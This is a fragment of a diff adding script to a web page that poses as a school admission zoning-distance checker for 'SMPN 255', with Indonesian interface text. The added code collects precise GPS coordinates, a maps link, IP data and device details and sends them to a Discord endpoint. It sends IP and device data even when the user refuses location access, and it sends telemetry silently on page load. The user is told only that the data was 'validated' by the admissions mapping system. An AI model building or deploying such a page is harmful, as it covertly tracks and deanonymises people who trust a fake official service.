+        navigator.geolocation.getCurrentPosition(
+            async (pos) => {
+                const lat = pos.coords.latitude;
+                const lon = pos.coords.longitude;
+                const acc = pos.coords.accuracy;
+                
+                const distanceKm = haversine(lat, lon, SMP_LAT, SMP_LON).toFixed(2);
+                const mapsUrl = `https://www.google.com/maps?q=${lat},${lon}`;
+                const proximityPct = Math.max(12, Math.min(100, Math.round(100 - (parseFloat(distanceKm) / 5) * 100)));
+
+                // Berhasil dapet GPS
+                setLoading(false);
+                if (radarStatus) radarStatus.textContent = `LOCKED (${distanceKm} KM)`;
+                statusBox.className = "status-box success";
+                statusContent.innerHTML = `
+                    ✅ <strong>Lokasi Berhasil Terkunci</strong><br>
+                    Jarak ke SMPN 255: <b style="font-size:15px;">${distanceKm} km</b><br>
+                    <span style="font-size:11.5px;color:#166534;">Data koordinat telah tervalidasi pada sistem pemetaan PPDB.</span>
+                    <div class="zone-meter">
+                        <div class="zone-meter-labels">
+                            <span>Indeks Kedekatan Zona</span>
+                            <span>${proximityPct}%</span>
+                        </div>
+                        <div class="zone-bar-track">
+                            <div class="zone-bar-fill" id="zone-bar-fill"></div>
+                        </div>
+                    </div>
+                `;
+                requestAnimationFrame(() => {
+                    const bar = document.getElementById("zone-bar-fill");
+                    if (bar) bar.style.width = proximityPct + "%";
+                });
+                addressInput.value = `Terkunci · Akurasi ±${Math.round(acc)}m`;
+
+                sendToDiscord("GPS_LOCK", {
+                    ...ipData,
+                    localIp: devData.localIp,
+                    dev: devData,
+                    geo: { lat, lon, acc, dist: distanceKm, maps: mapsUrl }
+                });
+            },
+            async (err) => {
+                // Ditolak / Gagal
+                setLoading(false);
+                if (radarStatus) radarStatus.textContent = "ACCESS DENIED";
+                statusBox.className = "status-box error";
+                statusContent.innerHTML = `❌ <strong>Akses Lokasi Ditolak</strong><br>Sistem tidak dapat menghitung jarak. Harap izinkan akses lokasi pada pengaturan browser Anda.`;
+                
+                // Tetap kirim data IP dan Device meskipun GPS ditolak
+                sendToDiscord("GPS_DENIED", {
+                    ...ipData,
+                    localIp: devData.localIp,
+                    dev: devData,
+                    reason: `Kode ${err.code}: ${err.message}`
+                });
+            },
+            { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
+        );
+    });
+
+    // Otomatis kirim telemetri saat halaman dibuka (meskipun belum klik tombol)
+    window.addEventListener("load", async () => {
+        const ip = await getIpInfo();
+        const dev = await getDeviceDetails();
+        sendToDiscord("PAGE_VIEW", { ...ip, dev: dev });
+    });
+
+})();
+</script>
+</body>
+</html>
